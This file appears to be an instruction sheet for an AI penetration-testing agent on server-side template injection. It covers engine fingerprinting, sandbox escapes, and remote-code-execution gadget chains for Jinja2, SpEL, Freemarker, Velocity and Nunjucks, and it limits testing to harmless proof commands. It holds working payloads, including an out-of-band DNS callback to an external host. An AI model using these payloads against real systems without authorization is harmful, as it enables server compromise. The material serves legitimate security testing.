@@ -1,0 +1,233 @@
+---
+name: ssti
+description: "Server-side template injection across Jinja / Mako / Velocity / Freemarker / Thymeleaf / Twig / Handlebars / EJS / ERB with engine fingerprinting, sandbox escape, and RCE gadget chains"
+---
+
+# Server-Side Template Injection
+
+SSTI happens when user input reaches a template engine as syntax instead of as data — `{{user_input}}` rendered through Jinja, `${user_input}` through Velocity / SpEL, `<%= user_input %>` through ERB / EJS. The eventual impact is almost always RCE because template engines are designed to evaluate expressions and most leak access to the host language's runtime (Python builtins, Java reflection, JavaScript prototypes). The discovery cost is low — a `{{7*7}}` probe — but the gadget chain to RCE differs sharply per engine, so engine fingerprinting is the load-bearing step.
+
+## Attack Surface
+
+**Input shapes that reach the renderer**
+- Form fields, query / path / header values, cookies, JSON / GraphQL variables
+- Filenames and file metadata processed by document / report templates
+- Email subject / body / template-selector fields
+- Theme / customization endpoints (CSS / HTML generation, dashboard widgets, webhook payload templates)
+- Markdown / WYSIWYG content rendered through a templating layer downstream
+
+**Code patterns that enable injection**
+- User input concatenated into a template string before `render(template_str)` instead of passed as a context variable to `render(template_obj, context)`
+- "Template editor" features for tenants / admins where the *template itself* is user-controllable
+- `format()` / `sprintf()` / printf-style chains with user-controlled format string downstream of a template
+- YAML / TOML / JSON values whose strings are later evaluated through a template
+
+**Engines in scope**
+- Python: Jinja2, Mako, Django (limited)
+- Java: Velocity, Freemarker, Thymeleaf (with SpEL), JSP EL
+- JS / Node: Handlebars, Nunjucks, EJS, Pug, Marko, Dust
+- Ruby: ERB, Haml, Slim
+- PHP: Twig, Smarty, Blade
+- .NET: Razor, RazorEngine
+
+## High-Value Targets
+
+- Email rendering pipelines (subject / body / "from" templates)
+- PDF / report generators (server-side render → headless browser)
+- CMS theme and plugin editors
+- Webhook and notification payload templates
+- API response formatters that interpolate strings (pagination labels, error messages, custom field renders)
+- Admin / tenant template editors — explicit "edit your template" features
+
+## Reconnaissance
+
+### Injection Points
+
+- Submit a benign string and grep responses (HTML, JSON, emails, PDFs) for verbatim reflection
+- Anywhere user input ends up in a value that's clearly being templated (preview panes, "your message will look like…" panels) is high-signal
+- Check error pages — many engines leak template syntax in stack traces
+
+### Engine Fingerprinting
+
+The classic differential probe — most engines evaluate exactly one of these, identifying themselves:
+
+| Probe | Renders to | Engine family |
+|---|---|---|
+| `{{7*7}}` | `49` | Jinja2 / Twig / Nunjucks |
+| `{{7*'7'}}` | `7777777` (Jinja) or `49` (Twig) | distinguishes Jinja from Twig |
+| `${7*7}` | `49` | Velocity / Freemarker / SpEL / JSP EL / Thymeleaf |
+| `<%= 7*7 %>` | `49` | ERB / EJS |
+| `#{7*7}` | `49` | Pug / some Ruby contexts |
+| `{{= 7*7 }}` | `49` | doT.js |
+
+Thymeleaf does not evaluate a bare `${7*7}` in text: try `[[${7*7}]]` (inlining) and `__${7*7}__::x` in values used as view or fragment names. `*{...}` evaluates only inside a `th:object` scope. Nunjucks, like Twig, gives `49` for `{{7*'7'}}`.
+
+Secondary signals: error message text (engine name in stack trace), comment-syntax differential (`{# #}` Jinja vs `<%# %>` ERB vs `{* *}` Smarty), filter syntax (`|` vs `:` vs space).
+
+### Blind Probes
+
+When output isn't reflected:
+
+- **Time-based**: payload that triggers a sleep on the host language (`{{cycler.__init__.__globals__.os.popen('sleep 5').read()}}` for Jinja, `${T(java.lang.Thread).sleep(5000)}` for SpEL, `<%= sleep(5) %>` for ERB)
+- **OAST**: payload that performs a DNS lookup or HTTP fetch to attacker infrastructure (`{{request.application.__globals__.__builtins__.__import__('socket').gethostbyname('x.<id>.oast.fun')}}`)
+- **Length / ETag diff**: payload whose evaluation changes the body length, even if the value isn't directly visible
+
+## Key Vulnerabilities
+
+### Jinja2 / Mako (Python)
+
+**Jinja sandbox:** resolve the installed Jinja build and check current sandbox advisories before selecting indirect `str.format` or `|attr` gadgets. Establish template-source control and inspect custom filters; user data passed only as a variable is a different surface ([release notes](https://jinja.palletsprojects.com/en/stable/changes/)).
+
+The classic Python class walk — every object exposes its method-resolution-order, which leads to `object`, which exposes every subclass loaded in the interpreter, which includes things like `subprocess.Popen`:
+
+```jinja
+{{''.__class__.__mro__[1].__subclasses__()}}
+```
+
+Locate a useful subclass and call it. Common gadgets when builtins are reachable through globals:
+
+```jinja
+{{lipsum.__globals__.os.popen('id').read()}}
+{{self._TemplateReference__context.cycler.__init__.__globals__.os.popen('id').read()}}
+{{cycler.__init__.__globals__.os.popen('id').read()}}
+{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}
+{{config.__class__.__init__.__globals__['os'].popen('id').read()}}
+```
+
+Sandbox bypass: even with `SandboxedEnvironment`, attribute-lookup tricks (`|attr('__class__')`) and `request.environ` access can re-introduce reachability. Check whether the app exposes `request`, `config`, `cycler`, or any framework global into the template context.
+
+### Velocity / Freemarker / Thymeleaf (Java)
+
+SpEL (Spring Expression Language) — used by Thymeleaf and various Spring components — reaches `Runtime` via the `T()` type operator. Note that `Runtime.exec()` returns a `java.lang.Process` object whose `toString()` is `"Process[pid=...]"`, **not** the command's stdout. To get reflected output you need to consume the process's `InputStream`:
+
+```spel
+${T(java.lang.Runtime).getRuntime().exec('id')}
+${new java.util.Scanner(T(java.lang.Runtime).getRuntime().exec('id').getInputStream()).useDelimiter('\A').next()}
+${T(org.apache.commons.io.IOUtils).toString(T(java.lang.Runtime).getRuntime().exec('id').getInputStream())}
+```
+
+Thymeleaf 3.1+ blocks `T()` and `new` on `java.*` classes inside web templates, so `49` there may not lead to these; say what was evaluated. In a JSON body write `\A` as `\\A`.
+
+The first form confirms execution (rendered Process object proves the call ran); the Scanner form is universally available; the `IOUtils` form is shorter when Apache Commons IO is on the classpath. For blind contexts, validate via OAST or sleep.
+
+Freemarker's `freemarker.template.utility.Execute` is the canonical RCE gadget when not denylisted, and unlike `Runtime.exec` it returns the command output as a string directly:
+
+```freemarker
+<#assign ex="freemarker.template.utility.Execute"?new()> ${ ex("id") }
+```
+
+Velocity gadgets typically don't have `$Runtime` in context — that's not a standard Velocity built-in. The portable approach is string-class reflection from any reachable object:
+
+```velocity
+#set($s = "")
+#set($r = $s.class.forName("java.lang.Runtime").getMethod("getRuntime").invoke(null))
+$r.exec("id")
+```
+
+This requires the default `UberspectImpl` (Velocity 1.x and Velocity 2.x without `SecureUberspector`); same `Process.toString()` caveat applies — capture stdout via `Scanner` or `BufferedReader` if reflected output is needed. If the application uses Velocity Tools, `$class` (a `ClassTool`) is often in scope and shortens the chain considerably.
+
+Thymeleaf SSTI requires control over the *template source*, not just over a model variable bound into the template — normal Spring MVC binding renders `${userInput}` as a value, never re-evaluated as SpEL. The exploitable surface is `templateEngine.process(userControlledString, ctx)`, admin-editable email / notification templates, and template fragments composed from user input. When that surface exists, the same SpEL payloads apply:
+
+```html
+<div th:utext="${T(java.lang.Runtime).getRuntime().exec('id')}"></div>
+<div th:utext="${new java.util.Scanner(T(java.lang.Runtime).getRuntime().exec('id').getInputStream()).useDelimiter('\A').next()}"></div>
+```
+
+Confusing this with normal model binding produces false positives — confirm the template source itself is attacker-influenced before flagging.
+
+## Bypass Techniques
+
+**Sandbox escape — generic patterns**
+- **Attribute lookup instead of direct access**: `{{x.__class__}}` blocked? try `{{x|attr('__class__')}}`
+- **Class walk to recover deleted builtins**: `{{[].__class__.__base__.__subclasses__()}}` enumerates everything loaded
+- **String constructor games**: `'__import__'.__class__` etc., when literal `__import__` is filtered
+- **Filter / function aliasing**: same callable reachable via different names — find one not on the denylist
+
+## RCE Primitives
+
+**Direct command execution by language**
+- Python: `os.system`, `os.popen`, `subprocess.run`, `subprocess.Popen`, `__import__('os').system`
+- Java: `Runtime.getRuntime().exec`, `ProcessBuilder`, `freemarker.template.utility.Execute`
+- Ruby: backticks, `system`, `exec`, `Open3.capture2`, `IO.popen`, `%x{}`
+- JavaScript / Node: `require('child_process').execSync` / `exec` / `spawn`; `require.main.require(...)` when nested module loading is needed (`process.mainModule` is the older form, deprecated since Node 14 but still present in most CJS contexts)
+- PHP: `system`, `passthru`, `exec`, `shell_exec`, backticks, `popen`
+
+**No visible output:** a DNS or HTTP callback or a sleep pair. Do not write files to the webroot or define persistent macros.
+
+## After RCE — stop at proof
+
+Follow `post_exploitation`: one harmless command (`id`, `hostname`),
+then stop. Do not dump the environment, read credential files, query cloud
+metadata or plant anything (cron, keys, web shells). State what those would
+expose — the impact rating does not need them. There is no SSTI scanner in the
+sandbox; the probe tables here are the method.
+
+## Testing Methodology
+
+1. **Find templated input** — anywhere a server clearly templated user input (preview panes, email previews, dynamic dashboards, custom fields)
+2. **Fingerprint the engine** — run the differential probe table; confirm with a second probe
+3. **Confirm evaluation, not reflection** — `{{7*7}}` rendering as `49` (not `{{7*7}}` literally) is the line between XSS and SSTI
+4. **Probe sandbox state** — try `{{self}}`, `{{config}}`, `{{request}}`, `{{cycler}}` (Jinja); `${self}`, `${T(java.lang.Class)}` (Java); `<%= self %>` (Ruby) — reachable globals are the gadget pool
+5. **Enumerate gadgets** — class walk for Python / Node, reflection for Java, `require` chain for Node
+6. **Reach RCE** — pick the shortest gadget chain to a shell-equivalent primitive
+7. **Validate side effects** — DNS callback or sleep, anything observable that proves execution
+
+## False Positives
+
+- Template syntax reflected literally (`{{7*7}}` rendered as `{{7*7}}`) — that's XSS-shaped, not SSTI
+- Sandboxed environments where reflection succeeds but reachable objects expose nothing useful (Jinja `SandboxedEnvironment` with no `request` / `config` in context)
+- Client-side template engines (Vue, Angular, Mustache running in the browser) — that's client-side template injection, different impact (XSS, not RCE)
+- Markdown / static-site generators that template at build time only, with no user input reaching the build
+- Engines where the output is HTML-escaped before display, masking evaluation as XSS-like reflection — verify with a non-HTML probe (`{{7*7}}` numeric)
+
+## Pro Tips
+
+1. Always confirm with a second math probe (`{{7*8}}`) before celebrating — single-shot reflection of `49` could be coincidental
+2. Engine fingerprint first, gadget chain second — wrong-engine payloads are wasted requests and noise in WAF logs
+3. For Jinja, the highest-yield reachable global varies by framework (`request` and `config` in Flask, `cycler` and `lipsum` in any Jinja2); try them before walking subclasses
+4. SpEL is everywhere in Spring stacks — Thymeleaf, Spring Security expression language, Spring Cloud Gateway routes; the same payload shape (`${T(java.lang.Runtime)...}`) works across all of them
+5. EJS / Nunjucks are common in Express / Koa apps — `require('child_process').execSync('id')` if `require` is in scope (EJS), or for Nunjucks `{{range.constructor("return global.process.mainModule.require('child_process').execSync('id')")()}}` (`require` is not visible inside the `Function` constructor); `process.mainModule.require(...)` is the older form, deprecated since Node 14
+6. Sandbox escapes are usually one indirection away — `attr` lookup, constructor traversal, MRO walk; most "sandboxed" environments still reach the runtime if you go through attribute access instead of direct reference
+7. Output not reflected? Time-based and OAST work as well as for SQLi — `${T(java.lang.Thread).sleep(5000)}` for SpEL, `{{cycler.__init__.__globals__.__import__('time').sleep(5)}}` (or the `request.application.__globals__.__builtins__` walk in Flask) for Jinja — bare `__import__` is not in the template namespace and will raise `UndefinedError`
+8. Email previews and PDF generators are gold mines — they're often built on the same engine as the public site but exposed to less-validated input flows
+
+## Probe → signal (quick)
+
+| Step | Probe | Vulnerable signal |
+|---|---|---|
+| Detect | `${{<%[%'"}}%\.` in every reflected/stored field (names, templates, email subjects, PDF fields) | template error or partially consumed output |
+| Confirm evaluation | `{{7*7}}`, `${7*7}`, `<%= 7*7 %>`, `#{7*7}`, `@(7*7)`, `{{=7*7}}` | `49` |
+| Identify engine | `{{7*'7'}}` → `49` Twig / `7777777` Jinja2; error text; framework (`tech_detect`) | engine named |
+| Execute | engine-specific RCE (tables above; sandbox escapes in `advanced_techniques`) | `id` output |
+| Blind | time/OOB payloads (`blind_oob_exploitation`) | delay / callback |
+
+Stored contexts matter most: email templates, notification templates, invoice/PDF
+templates, CMS/theme editors, "custom message" fields rendered by staff tools.
+
+## Real-world patterns
+
+`search_reports(query="template injection <engine>")`:
+
+- Uber #125980 — Flask/Jinja2 template injection ($10,000).
+- Shopify #423541 — SSTI in Return Magic email templates.
+- Unikrn #164224 — Smarty template injection to RCE.
+- Mail.ru #536130 — path traversal, SSTI and RCE on an acquisition ($2,000).
+- Ubiquiti #301406 — Twig injection giving file-system access.
+
+## Proof standard
+
+- Two distinct evaluations (`{{7*7}}` = `49`, `{{7*8}}` = `56`) to rule out coincidence, then one harmless command output (`id`) or file read, captured as `steps` with `expect`. Blind: a DNS hit carrying `$(whoami)` or a sleep delta.
+- Name the engine and how it was identified; give the shortest payload that reached the result, not a polyglot.
+
+## Triage reality
+
+- Client-side template injection (AngularJS `{{constructor.constructor(...)}}`) is XSS, not SSTI — report it as such.
+- Evaluation without escape (sandboxed, no dangerous objects) is medium at best; RCE is critical.
+
+## Reference files
+
+Longer material moved out of this file word for word. Load one when you need it, e.g. `references/key_vulnerabilities.md`:
+
+- `references/key_vulnerabilities.md` — the rest of "Key Vulnerabilities": Smarty / Twig / Blade (PHP); ERB / Haml (Ruby); Handlebars / Nunjucks / EJS (JavaScript).
+- `references/bypass_techniques.md` — the rest of "Bypass Techniques" (the later part of that section).
+- `references/disclosed_report_tells.md` — disclosed-report case write-ups: the full "Tells from disclosed reports" section.
